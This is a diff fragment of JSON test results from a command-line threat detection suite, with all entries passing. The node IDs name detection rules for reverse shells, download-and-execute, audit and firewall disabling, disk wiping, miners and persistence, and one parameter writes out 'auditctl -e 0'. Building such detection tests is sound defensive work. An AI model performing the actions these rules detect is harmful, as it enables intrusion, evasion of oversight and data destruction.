+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[source-FIREWALL_DISABLE_V1-argv16-benign16-60-high-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[source-FILE_IMMUTABLE_SET_V1-argv17-benign17-50-medium-persistence]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[source-SSH_AUTHORIZED_KEYS_WRITE_V1-argv18-benign18-85-critical-persistence]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[source-ROOT_USER_ADD_V1-argv19-benign19-85-critical-privilege_configuration]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-BASH_SOCKET_SHELL_V1-argv0-benign0-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-NETCAT_EXEC_SHELL_V1-argv1-benign1-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-SOCAT_SHELL_V1-argv2-benign2-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-PYTHON_SOCKET_SHELL_V1-argv3-benign3-95-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-PERL_SOCKET_SHELL_V1-argv4-benign4-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-PHP_SOCKET_SHELL_V1-argv5-benign5-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-RUBY_SOCKET_SHELL_V1-argv6-benign6-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-DOWNLOAD_PIPE_SHELL_V1-argv7-benign7-75-high-staged_execution]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-DECODE_PIPE_SHELL_V1-argv8-benign8-70-high-encoded_execution]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-SHELL_HISTORY_DISABLE_V1-argv9-benign9-35-medium-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-AUDIT_DISABLE_V1-argv10-benign10-85-critical-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-SETUID_SHELL_V1-argv11-benign11-80-critical-privilege_configuration]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-RAW_DEVICE_OVERWRITE_V1-argv12-benign12-100-critical-destructive_command]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-RECURSIVE_ROOT_DELETE_V1-argv13-benign13-100-critical-destructive_command]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-STRATUM_MINER_V1-argv14-benign14-60-high-resource_abuse]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-SELINUX_ENFORCE_DISABLE_V1-argv15-benign15-85-critical-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-FIREWALL_DISABLE_V1-argv16-benign16-60-high-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-FILE_IMMUTABLE_SET_V1-argv17-benign17-50-medium-persistence]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-SSH_AUTHORIZED_KEYS_WRITE_V1-argv18-benign18-85-critical-persistence]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[type-ROOT_USER_ADD_V1-argv19-benign19-85-critical-privilege_configuration]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-BASH_SOCKET_SHELL_V1-argv0-benign0-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-NETCAT_EXEC_SHELL_V1-argv1-benign1-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-SOCAT_SHELL_V1-argv2-benign2-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-PYTHON_SOCKET_SHELL_V1-argv3-benign3-95-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-PERL_SOCKET_SHELL_V1-argv4-benign4-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-PHP_SOCKET_SHELL_V1-argv5-benign5-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-RUBY_SOCKET_SHELL_V1-argv6-benign6-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-DOWNLOAD_PIPE_SHELL_V1-argv7-benign7-75-high-staged_execution]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-DECODE_PIPE_SHELL_V1-argv8-benign8-70-high-encoded_execution]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-SHELL_HISTORY_DISABLE_V1-argv9-benign9-35-medium-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-AUDIT_DISABLE_V1-argv10-benign10-85-critical-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-SETUID_SHELL_V1-argv11-benign11-80-critical-privilege_configuration]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-RAW_DEVICE_OVERWRITE_V1-argv12-benign12-100-critical-destructive_command]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-RECURSIVE_ROOT_DELETE_V1-argv13-benign13-100-critical-destructive_command]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-STRATUM_MINER_V1-argv14-benign14-60-high-resource_abuse]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-SELINUX_ENFORCE_DISABLE_V1-argv15-benign15-85-critical-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-FIREWALL_DISABLE_V1-argv16-benign16-60-high-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-FILE_IMMUTABLE_SET_V1-argv17-benign17-50-medium-persistence]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-SSH_AUTHORIZED_KEYS_WRITE_V1-argv18-benign18-85-critical-persistence]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[executable-ROOT_USER_ADD_V1-argv19-benign19-85-critical-privilege_configuration]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-BASH_SOCKET_SHELL_V1-argv0-benign0-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-NETCAT_EXEC_SHELL_V1-argv1-benign1-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-SOCAT_SHELL_V1-argv2-benign2-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-PYTHON_SOCKET_SHELL_V1-argv3-benign3-95-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-PERL_SOCKET_SHELL_V1-argv4-benign4-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-PHP_SOCKET_SHELL_V1-argv5-benign5-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-RUBY_SOCKET_SHELL_V1-argv6-benign6-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-DOWNLOAD_PIPE_SHELL_V1-argv7-benign7-75-high-staged_execution]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-DECODE_PIPE_SHELL_V1-argv8-benign8-70-high-encoded_execution]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-SHELL_HISTORY_DISABLE_V1-argv9-benign9-35-medium-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-AUDIT_DISABLE_V1-argv10-benign10-85-critical-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-SETUID_SHELL_V1-argv11-benign11-80-critical-privilege_configuration]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-RAW_DEVICE_OVERWRITE_V1-argv12-benign12-100-critical-destructive_command]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-RECURSIVE_ROOT_DELETE_V1-argv13-benign13-100-critical-destructive_command]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-STRATUM_MINER_V1-argv14-benign14-60-high-resource_abuse]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-SELINUX_ENFORCE_DISABLE_V1-argv15-benign15-85-critical-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-FIREWALL_DISABLE_V1-argv16-benign16-60-high-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-FILE_IMMUTABLE_SET_V1-argv17-benign17-50-medium-persistence]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-SSH_AUTHORIZED_KEYS_WRITE_V1-argv18-benign18-85-critical-persistence]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[dispatch-ROOT_USER_ADD_V1-argv19-benign19-85-critical-privilege_configuration]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-BASH_SOCKET_SHELL_V1-argv0-benign0-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-NETCAT_EXEC_SHELL_V1-argv1-benign1-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-SOCAT_SHELL_V1-argv2-benign2-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-PYTHON_SOCKET_SHELL_V1-argv3-benign3-95-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-PERL_SOCKET_SHELL_V1-argv4-benign4-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-PHP_SOCKET_SHELL_V1-argv5-benign5-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-RUBY_SOCKET_SHELL_V1-argv6-benign6-90-critical-network_shell]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-DOWNLOAD_PIPE_SHELL_V1-argv7-benign7-75-high-staged_execution]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-DECODE_PIPE_SHELL_V1-argv8-benign8-70-high-encoded_execution]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-SHELL_HISTORY_DISABLE_V1-argv9-benign9-35-medium-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-AUDIT_DISABLE_V1-argv10-benign10-85-critical-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-SETUID_SHELL_V1-argv11-benign11-80-critical-privilege_configuration]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-RAW_DEVICE_OVERWRITE_V1-argv12-benign12-100-critical-destructive_command]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-RECURSIVE_ROOT_DELETE_V1-argv13-benign13-100-critical-destructive_command]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-STRATUM_MINER_V1-argv14-benign14-60-high-resource_abuse]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-SELINUX_ENFORCE_DISABLE_V1-argv15-benign15-85-critical-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-FIREWALL_DISABLE_V1-argv16-benign16-60-high-defense_evasion]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-FILE_IMMUTABLE_SET_V1-argv17-benign17-50-medium-persistence]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-SSH_AUTHORIZED_KEYS_WRITE_V1-argv18-benign18-85-critical-persistence]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_every_rule_rejects_incomplete_irrelevant_or_forged_dispatch[pid-ROOT_USER_ADD_V1-argv19-benign19-85-critical-privilege_configuration]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[pid-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[pid-731]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[pid-0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[pid-2147483648]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[ppid--1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[uid-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[started_at-not-a-time]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[started_at-2026-11-14T03:00:00]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[started_at-123]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[command_line_complete-true]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[command_line_complete-1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[command_line-auditctl -e 0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[command_line-value12]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[command_line-value13]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[command_line-value14]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[command_line-value15]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[command_line-value16]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[executable-None]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[executable-auditctl]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[executable-/usr/../bin/auditctl]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_malformed_direct_event_fails_closed[name-]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv2]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv3]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv4]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv5]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv6]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv7]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv8]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv9]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv10]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv11]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv12]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_command_line.py::test_benign_help_comments_strings_and_missing_operations_are_quiet[argv13]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
